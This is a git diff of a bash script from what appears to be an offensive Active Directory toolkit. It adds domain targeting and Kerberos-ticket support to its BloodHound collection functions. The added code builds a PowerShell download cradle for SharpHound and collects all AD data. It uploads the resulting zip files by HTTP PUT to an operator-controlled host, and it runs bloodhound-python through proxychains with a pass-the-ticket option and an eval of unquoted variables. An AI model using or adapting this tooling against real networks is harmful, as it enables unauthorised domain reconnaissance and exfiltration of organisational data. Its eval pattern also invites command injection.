@@ -27,7 +27,12 @@ download_sharphound() {
     fi
     output_cmd=$(generate_iwr_cradle SharpHound.ps1)
     set_windows_temp_dir
-    output_cmd+="Invoke-BloodHound -CollectionMethod All -OutputDirectory $temp_dir -OutputPrefix 'audit';"
+    local target_domain_local=""
+    if [[ ! -z $target_domain ]]; then
+        target_domain_local="-Domain $target_domain"
+    fi
+
+    output_cmd+="Invoke-BloodHound $target_domain_local -CollectionMethod All -OutputDirectory $temp_dir -OutputPrefix 'audit';"
     output_cmd+='Get-ChildItem -Filter "audit*.zip" -Path '$temp_dir' | ForEach-Object { Invoke-WebRequest -Uri "http://'"$http_ip"':'"$http_port"'/$_" -InFile $_.FullName -Method Put -UseBasicParsing };'
     echo "$output_cmd"
 }
@@ -249,8 +254,8 @@ run_bloodhound_python() {
         echo "Username is not set."
         return 1
     fi
-    if [[ -z "$password" ]]; then
-        echo "Password is not set"
+    if [[ -z "$password" ]] && [[ -z $KRB5CCNAME ]]; then
+        echo "Password is not set and KRB5CCNAME is not set."
         return 1
     fi
     if [[ -z "$domain" ]]; then
@@ -267,6 +272,17 @@ run_bloodhound_python() {
             break
         fi
     done
-    python -m bloodhound -dc $dc_host -ns $ns_ip -u $username -p $password -d $domain -c All --zip
+    
+    local command
+    if [[ ! -z $KRB5CCNAME ]]; then
+        echo "Running BloodHound with Kerberos ticket $KRB5CCNAME"
+        command="KRB5CCNAME=\"$KRB5CCNAME\" ${proxychain_command}python -m bloodhound -dc $dc_host -ns $ns_ip  -u \"$username\" -d \"$domain\" -k -no-pass -c All --zip"
+
+    else
+        echo "Running BloodHound with username $username and password for domain $domain"
+        command="${proxychain_command}python -m bloodhound -dc $dc_host -ns $ns_ip -u $username -p $password -d $domain -c All --zip"
+    fi
+    echo "Executing command: $command"
+    eval "$command"
     
 }
